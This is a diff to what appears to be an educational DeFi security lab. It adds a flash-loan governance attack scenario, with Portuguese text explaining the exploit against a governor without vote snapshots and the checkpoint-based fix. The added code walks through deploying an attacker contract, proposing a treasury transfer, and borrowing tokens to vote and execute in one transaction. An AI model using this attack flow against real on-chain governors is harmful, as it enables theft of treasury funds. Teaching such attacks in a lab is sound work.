@@ -314,6 +314,8 @@ async function deployArtifact(file, name, args = [], value, log) {
 const FLASH_ABI = ['function attack(uint256)', 'function poolBalance() view returns (uint256)', 'function getSpotPrice() view returns (uint256)'];
 const LEND_ABI = ['function depositCollateral(uint256)', 'function borrow(uint256)', 'function collateralOf(address) view returns (uint256)', 'function debtOf(address) view returns (uint256)', 'function isLiquidatable(address) view returns (bool)', 'function collateralValue(address) view returns (uint256)'];
 const PRICE_ABI = ['function price() view returns (uint256)'];
+const GOV_ABI = ['function propose(address) returns (uint256)', 'function quorum() view returns (uint256)'];
+const ATK_GOV_ABI = ['function attack(uint256,uint256)'];
 const lab = {}; // estado por ataque (so memoria da aba)
 const BATCH_ABI = ['function batchTransfer(address[] receivers, uint256 value)', 'function balanceOf(address) view returns (uint256)'];
 const HALF = 2n ** 255n;
@@ -574,6 +576,39 @@ const ATTACKS = {
       const [col1, debt1] = await Promise.all([readUint(l.lend, LEND_ABI, 'collateralOf', [wallet.address]), readUint(l.lend, LEND_ABI, 'debtOf', [wallet.address])]);
       log(r.ok ? `Explorado: a Eve quitou ${fmtTok(debt0 - debt1)} A da minha dívida e levou ${fmtTok(col0 - col1)} B do meu colateral (que valiam ${fmtTok(col0 - col1)} A ao preço justo): perdi ${fmtTok(col0 - col1 - (debt0 - debt1))} A de valor, com uma posição que nunca esteve insolvente.`
         : `Bloqueado: a liquidação reverteu e continuo com ${fmtTok(col1)} B de colateral e ${fmtTok(debt1)} A de dívida.`, r.ok ? 'err' : 'ok');
+    } }],
+  },
+  gov: {
+    title: '🗳️ Governança por flash loan (voto sem snapshot)',
+    text: 'O governor soma ao voto o saldo de tokens de quem vota NO MOMENTO do voto. O quórum é de 600 GOV e o tesouro tem 2 ETH. Você não tem GOV nenhum, mas um flash loan empresta 1.000 GOV por uma transação: o seu contrato pega o empréstimo, vota (1.000 ≥ 600), executa a proposta (o tesouro vai para o beneficiário que você escolheu) e devolve os tokens. No governor corrigido o peso do voto é o saldo no bloco do snapshot (quando a proposta foi criada), via checkpoints: tokens emprestados depois valem 0, o quórum não é atingido e a execução reverte com "sem quorum". O dinheiro é de verdade: o ETH do tesouro.',
+    async rows() {
+      const g = lab.gov?.mode === cfg.mode ? lab.gov : null;
+      if (!g) return [['governor', '—', 'clique em "Preparar"']];
+      const [tre, atk, mine] = await Promise.all([rpc('eth_getBalance', [g.gov, 'latest']), g.attacker ? rpc('eth_getBalance', [g.attacker, 'latest']) : '0x0', readUint(g.token, TOKEN_ABI, 'balanceOf', [wallet.address])]);
+      return [['tesouro do governor', short(g.gov), `${fmtEth(tre)} ETH`], ['meu contrato atacante (recebe o tesouro)', g.attacker ? short(g.attacker) : '—', `${fmtEth(atk)} ETH`], ['meus GOV', short(wallet.address), fmtTok(mine)]];
+    },
+    steps: [{ label: 'Preparar: token GOV, flash lender (1.000 GOV) e governor com 2 ETH', async run(log) {
+      log('Criando o token de governança, o flash lender, o governor (quórum 600 GOV, tesouro 2 ETH). Na rede de ~12 s leva cerca de 30 s. Aguarde…');
+      const g = await labApi('/api/lab/gov/new', {});
+      if (!g.gov) throw new Error(g.error ?? 'não foi possível preparar');
+      lab.gov = { ...g, mode: cfg.mode, attacker: null, id: null };
+      log(cfg.mode === 'vulnerable' ? 'Governor VULNERÁVEL: o peso do voto é o balanceOf de quem vota, no momento do voto.' : 'Governor CORRIGIDO: o peso do voto é o saldo no bloco do snapshot (criação da proposta).', 'ok');
+    } }, { label: 'Implantar o contrato atacante e criar a proposta (tesouro → meu contrato)', async run(log) {
+      const g = lab.gov; if (g?.mode !== cfg.mode) throw new Error('prepare o governor antes (no modo atual)');
+      log('Implantando GovFlashAttacker(lender, governor).');
+      g.attacker = await deployArtifact('GovFlashAttacker', 'GovFlashAttacker', [g.lender, g.gov], undefined, log);
+      log('Criando a proposta: propose(meu contrato) — se passar, o tesouro vai para ele. Qualquer um pode propor.');
+      g.id = BigInt(await rpc('eth_call', [{ from: wallet.address, to: g.gov, data: callData(GOV_ABI, 'propose', [g.attacker]) }, 'latest']));
+      g.block = parseInt((await waitReceipt(await wallet.send({ to: g.gov, data: callData(GOV_ABI, 'propose', [g.attacker]), gas: '0x7a120' }), log)).blockNumber, 16);
+      log(`Proposta #${g.id} criada${cfg.mode === 'vulnerable' ? '.' : ' (o snapshot do poder de voto é este bloco: eu tinha 0 GOV)'}. Ela ainda tem 0 votos; o quórum é 600 GOV.`, 'ok');
+    } }, { label: 'Atacar: flash loan de 1.000 GOV → votar → executar → devolver', async run(log) {
+      const g = lab.gov; if (g?.mode !== cfg.mode || !g.attacker) throw new Error('prepare e crie a proposta antes (no modo atual)');
+      // rede de blocos por tempo: espera o proximo bloco (a simulacao roda no ultimo bloco); em rede que so minera com tx (anvil) segue apos ~16 s
+      for (let i = 0; i < 4 && parseInt(await rpc('eth_blockNumber', []), 16) <= g.block; i++) { log('Aguardando o próximo bloco: o voto só vale depois do bloco do snapshot…'); await new Promise((r) => setTimeout(r, 4000)); }
+      log('Na mesma transação: pega 1.000 GOV emprestados, vota na proposta, executa e devolve os 1.000 GOV ao lender.');
+      const r = await simulateAndSend(g.attacker, callData(ATK_GOV_ABI, 'attack', [g.id, ethers.parseEther('1000')]), log, '0x1e8480');
+      const [tre, atk] = await Promise.all([rpc('eth_getBalance', [g.gov, 'latest']), rpc('eth_getBalance', [g.attacker, 'latest'])]);
+      log(r.status === '0x1' ? `Explorado: o tesouro foi para o meu contrato (${fmtEth(atk)} ETH) usando 1.000 GOV que eu nunca tive.` : `Bloqueado: a tx reverteu. O tesouro segue com ${fmtEth(tre)} ETH.`, r.status === '0x1' ? 'err' : 'ok');
     } }],
   },
 };
